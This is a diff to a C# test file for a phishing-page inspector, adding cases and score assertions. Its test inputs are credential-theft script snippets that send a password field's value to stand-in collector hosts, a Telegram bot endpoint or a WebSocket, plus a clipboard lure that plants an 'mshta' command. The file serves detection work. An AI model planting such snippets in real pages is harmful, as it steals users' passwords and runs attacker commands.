@@ -59,6 +59,7 @@ public sealed class HiddenContentTests
     [InlineData(Password + "<script>$.ajax({ type: 'POST', url: '" + To + "', data: p.value })</script>")]
     [InlineData(Password + "<script>$.post('" + To + "', p.value)</script>")]
     [InlineData(Password + "<script>new Image().src = '" + To + "?' + p.value</script>")]
+    [InlineData(Password + "<script>var i = new Image(); i.src = '" + To + "?' + p.value</script>")]
     [InlineData(Password + "<script>new WebSocket('wss://collect.phish-test.sbs/p').send(p.value)</script>")]
     [InlineData(Password + "<script>fetch('https://api.telegram.org/bot1:a/sendMessage?text=' + p.value)</script>")]
     [InlineData("<iframe srcdoc=\"<form action='" + To + "'>&lt;input type=password></form>\"></iframe>")]
@@ -97,6 +98,8 @@ public sealed class HiddenContentTests
         static PageEvidence Inspect(string content) => PageInspector.Inspect($"<title>Garden</title>{Password}{content}", new Uri("https://garden.example/login"));
 
         Assert.Equal((0, false), (Inspect($"<script>fetch('{To}')</script>").Score, Inspect("<script src=app.js></script>").Findings.Any(AnalysisGap.IsIn)));
+        Assert.Equal(0, PageInspector.Inspect($"<form action='https://garden-api.onrender.com/login'>{Password}</form>", new Uri("https://garden.onrender.com/")).Score);
+        Assert.Equal(25, PageInspector.Inspect($"<form action='https://garden-api.pages.dev/login'>{Password}</form>".Replace("pages.dev", "vercel.app", StringComparison.Ordinal), new Uri("https://garden.onrender.com/")).Score);
         Assert.Equal(40, Inspect("<script>fetch('https://api.telegram.org/bot1:a/sendMessage')</script>").Score);
         Assert.Equal(60, PageInspector.Inspect("<iframe srcdoc=\"Press Win+R &lt;script&gt;navigator.clipboard.writeText('mshta x')&lt;/script&gt;\"></iframe>", new Uri("https://garden.example/")).Score);
     }
